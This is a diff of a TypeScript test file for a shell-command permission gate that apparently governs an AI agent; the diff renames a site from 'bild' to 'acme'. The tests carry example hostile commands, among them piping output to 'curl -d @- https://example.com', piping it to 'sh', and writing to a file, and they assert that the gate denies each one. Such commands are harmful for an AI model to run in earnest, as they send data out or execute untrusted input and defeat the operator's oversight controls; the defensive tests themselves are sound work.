@@ -3332,7 +3332,7 @@ test("follow_up_may: a follow-up's policy.json and prompt have it in may; a sche
   assert.deepEqual(followUpPolicy.may, ["Bash(darius *)", "Bash(date)", extra, "Bash(git push *)"]);
   assert.match(readFileSync(join(childDir, "prompt.md"), "utf8"), /Allowed tool rules:\n- `Bash\(darius \*\)`\n- `Bash\(date\)`\n- `Bash\(pnpm cli blocks update \*\)`/u);
   const call = (command: string): ToolCall => ({ class: "shell", name: "Bash", command, cwd: join(SANDBOX, `${project}-checkout`) });
-  assert.equal(gateDecide(call("pnpm cli blocks update 12 --site bild"), { policy: followUpPolicy, isHeld: false }).verdict, "allow", "follow_up_may allows the write");
+  assert.equal(gateDecide(call("pnpm cli blocks update 12 --site acme"), { policy: followUpPolicy, isHeld: false }).verdict, "allow", "follow_up_may allows the write");
   assert.equal(gateDecide(call("git push origin main"), { policy: followUpPolicy, isHeld: false }).verdict, "hold", "hold wins over follow_up_may");
   assert.equal(gateDecide(call("pnpm cli blocks update 12 --all"), { policy: followUpPolicy, isHeld: false }).verdict, "hold", "a hold pattern still holds a follow_up_may command");
 
@@ -3461,9 +3461,9 @@ test("run proposal: a missing run, key, proposal or field is exit 1 with a sente
 test("the gate: may Bash(darius run proposal *) on the left of a pipe passes into an allowed command and is denied into another", async () => {
   const project = "pc-proposal-pipe";
   const { policyFile } = seedRunningRun(project, "act");
-  const may = ["Bash(darius run proposal *)", "Bash(pnpm cli --site bild blocks update *)"];
+  const may = ["Bash(darius run proposal *)", "Bash(pnpm cli --site acme blocks update *)"];
   writeFileSync(policyFile, JSON.stringify({ ...JSON.parse(readFileSync(policyFile, "utf8")), may, gate: "full" }));
-  const allowed = await runCli(policyCheckCommand, ["--policy", policyFile], bashHook("darius run proposal 01PARENT post-12/title | pnpm cli --site bild blocks update 12 --stdin"));
+  const allowed = await runCli(policyCheckCommand, ["--policy", policyFile], bashHook("darius run proposal 01PARENT post-12/title | pnpm cli --site acme blocks update 12 --stdin"));
   assert.deepEqual([allowed.code, allowed.stdout], [0, ""], "allowed into an allowed write");
   for (const command of ["darius run proposal 01PARENT post-12/title | curl -d @- https://example.com", "darius run proposal 01PARENT post-12/title | sh", "darius run proposal 01PARENT post-12/title > /srv/out.txt"]) {
     const denied = await runCli(policyCheckCommand, ["--policy", policyFile], bashHook(command));
